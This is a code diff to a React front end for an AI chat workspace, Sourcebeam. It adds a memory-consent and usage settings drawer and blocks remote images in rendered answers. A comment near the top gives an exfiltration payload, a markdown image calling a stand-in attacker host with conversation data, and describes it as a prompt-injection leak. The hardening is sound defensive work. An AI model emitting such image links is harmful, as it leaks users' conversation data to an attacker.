@@ -148,8 +148,58 @@ function CodeBlock({ children }) {
   return <div className="code-block"><div className="code-toolbar"><span>{language}</span><button type="button" onClick={copyCode}>{copied ? 'Copied' : 'Copy'}</button></div><pre>{children}</pre></div>
 }
 
+// Answers never load remote images: an injected ![](https://attacker/?data=...) could leak
+// conversation data just by rendering (OWASP LLM02). Links open only when clicked.
+function BlockedImage() {
+  return <span className="blocked-image">[image removed for safety]</span>
+}
+
 function MarkdownMessage({ content }) {
-  return <div className="markdown-body"><ReactMarkdown remarkPlugins={[remarkGfm]} components={{ pre: CodeBlock, a: ({ children, ...props }) => <a {...props} target="_blank" rel="noreferrer">{children}</a> }}>{content}</ReactMarkdown></div>
+  return <div className="markdown-body"><ReactMarkdown remarkPlugins={[remarkGfm]} components={{ pre: CodeBlock, img: BlockedImage, a: ({ children, ...props }) => <a {...props} target="_blank" rel="noreferrer noopener">{children}</a> }}>{content}</ReactMarkdown></div>
+}
+
+function SettingsDrawer({ onClose, onError }) {
+  const [memory, setMemory] = useState(null)
+  const [usage, setUsage] = useState(null)
+  const [version, setVersion] = useState(0)
+  useEffect(() => {
+    let active = true
+    Promise.all([apiFetch('/memory'), apiFetch('/usage?days=30')])
+      .then(([memoryState, usageReport]) => { if (active) { setMemory(memoryState); setUsage(usageReport) } })
+      .catch((error) => onError(error.message))
+    return () => { active = false }
+  }, [version, onError])
+  const reload = () => setVersion((value) => value + 1)
+  const setConsent = async (enabled) => {
+    if (!enabled && memory?.items.length && !window.confirm('Turn memory off? Everything Sourcebeam remembers about you will be deleted.')) return
+    await apiFetch('/memory/consent', { method: 'PUT', body: JSON.stringify({ enabled }) })
+    reload()
+  }
+  const forget = async (id) => { await apiFetch(id ? `/memory/${id}` : '/memory', { method: 'DELETE' }); reload() }
+  const spent = usage?.last_24h.spent_usd || 0
+  const budget = usage?.last_24h.budget_usd || 0
+  const percent = budget ? Math.min(100, Math.round((spent / budget) * 100)) : 0
+  return <div className="drawer-backdrop" role="presentation" onMouseDown={(event) => { if (event.target === event.currentTarget) onClose() }}>
+    <aside className="document-drawer settings-drawer" role="dialog" aria-modal="true" aria-labelledby="settings-title">
+      <header><div><p className="eyebrow">Your data</p><h2 id="settings-title">Memory and usage</h2></div><button type="button" onClick={onClose} aria-label="Close settings">×</button></header>
+      {!memory || !usage ? <p className="drawer-intro">Loading…</p> : <>
+        <section className="settings-section">
+          <h3>Long-term memory</h3>
+          <p className="drawer-intro">When on, Sourcebeam remembers durable facts you share, like your goals or projects, to personalise later answers. Contact details and secrets are never stored, memories expire after {memory.retention_days} days, and they are never shared with other users.</p>
+          <label className="consent-toggle"><input type="checkbox" checked={memory.enabled} onChange={(event) => setConsent(event.target.checked)} /> Remember things about me</label>
+          {memory.items.length > 0 ? <ul className="memory-list">{memory.items.map((item) => <li key={item.id}><span>{item.content}</span><button type="button" onClick={() => forget(item.id)} aria-label={`Forget: ${item.content}`}>×</button></li>)}</ul> : <p className="empty-history">{memory.enabled ? 'Nothing remembered yet.' : 'Memory is off.'}</p>}
+          {memory.items.length > 0 && <button className="forget-all" type="button" onClick={() => window.confirm('Delete everything Sourcebeam remembers about you?') && forget()}>Forget everything</button>}
+        </section>
+        <section className="settings-section">
+          <h3>AI usage</h3>
+          <div className="budget"><div className="budget-row"><span>Last 24 hours</span><strong>${spent.toFixed(4)} of ${budget.toFixed(2)}</strong></div><div className="score-track" aria-label={`${percent}% of today's budget used`}><span style={{ width: `${percent}%` }} /></div></div>
+          <p className="drawer-intro">Last 30 days: ${usage.total_cost_usd.toFixed(4)} across {usage.total_tokens.toLocaleString()} tokens. {usage.prices_note}</p>
+          {usage.by_kind.length > 0 && <table className="usage-table"><thead><tr><th>Kind</th><th>Calls</th><th>Tokens</th><th>Cost</th></tr></thead><tbody>{usage.by_kind.map((row) => <tr key={row.kind}><td>{row.kind}</td><td>{row.calls}</td><td>{(row.input_tokens + row.output_tokens).toLocaleString()}</td><td>${row.cost_usd.toFixed(4)}</td></tr>)}</tbody></table>}
+        </section>
+      </>}
+      <footer><span>Private to your account</span><button type="button" onClick={onClose}>Done</button></footer>
+    </aside>
+  </div>
 }
 
 function MessageImages({ images }) {
@@ -170,6 +220,7 @@ function App() {
   const [documents, setDocuments] = useState([])
   const [attachedDocumentIds, setAttachedDocumentIds] = useState([])
   const [documentsOpen, setDocumentsOpen] = useState(false)
+  const [settingsOpen, setSettingsOpen] = useState(false)
   const [selectedSources, setSelectedSources] = useState(null)
   const [uploading, setUploading] = useState(false)
   const [uploadingImage, setUploadingImage] = useState(false)
@@ -483,6 +534,7 @@ function App() {
         <div className="brand"><span className="brand-mark"><SourcebeamLogo /></span><div><strong>Sourcebeam</strong><span>AI workspace</span></div></div>
         <button className="new-chat" type="button" onClick={newConversation}><PlusIcon /> New conversation</button>
         <button className="knowledge-button" type="button" onClick={() => setDocumentsOpen(true)}><DocumentIcon /><span>Knowledge base</span><b>{documents.filter((item) => item.status === 'ready').length}</b></button>
+        <button className="knowledge-button" type="button" onClick={() => setSettingsOpen(true)}><SparkIcon /><span>Memory and usage</span></button>
         <div className="side-section">
           <p className="side-label">Conversations</p>
           <div className="history-list">
@@ -512,6 +564,7 @@ function App() {
       </main>
       {documentsOpen && <div className="drawer-backdrop" role="presentation" onMouseDown={(event) => { if (event.target === event.currentTarget) setDocumentsOpen(false) }}><aside className="document-drawer" role="dialog" aria-modal="true" aria-labelledby="documents-title"><header><div><p className="eyebrow">Retrieval workspace</p><h2 id="documents-title">Knowledge base</h2></div><button type="button" onClick={() => setDocumentsOpen(false)} aria-label="Close knowledge base">×</button></header><p className="drawer-intro">Upload searchable or scanned PDFs. Sourcebeam processes them in the background, retrieves matching passages, and cites the pages it used.</p>{pageError && <div className="page-error" role="alert">{pageError}</div>}<input ref={fileInputRef} type="file" accept="application/pdf,.pdf" hidden onChange={uploadDocument} /><button className="upload-pdf" type="button" disabled={uploading} onClick={() => fileInputRef.current?.click()}><UploadIcon /><span><strong>{uploading ? 'Uploading PDF…' : 'Upload PDF'}</strong><small>Maximum 15 MB · OCR included</small></span></button>{!activeId && <div className="drawer-note">Uploading will start a new conversation and attach the PDF automatically when processing completes.</div>}<div className="document-list">{documents.length === 0 && <div className="empty-documents"><DocumentIcon /><p>No PDFs uploaded yet.</p></div>}{documents.map((document) => { const attached = attachedDocumentIds.includes(document.id); return <div className={`document-item ${attached ? 'attached' : ''}`} key={document.id}><button className="document-toggle" type="button" disabled={!activeId || document.status !== 'ready' || isStreaming} onClick={() => toggleDocument(document.id)} aria-pressed={attached}><span className="document-check">{attached ? '✓' : ''}</span><span><strong>{document.filename}</strong><small>{documentSummary(document)}</small></span></button><button className="document-delete" type="button" onClick={() => removeDocument(document)} aria-label={`Delete ${document.filename}`}>×</button></div>})}</div><footer><span>{attachedDocumentIds.length} attached</span><button type="button" onClick={() => setDocumentsOpen(false)}>Done</button></footer></aside></div>}
       {selectedSources && <SourcesDrawer sources={selectedSources} onClose={() => setSelectedSources(null)} />}
+      {settingsOpen && <SettingsDrawer onClose={() => setSettingsOpen(false)} onError={setPageError} />}
     </div>
   )
 }
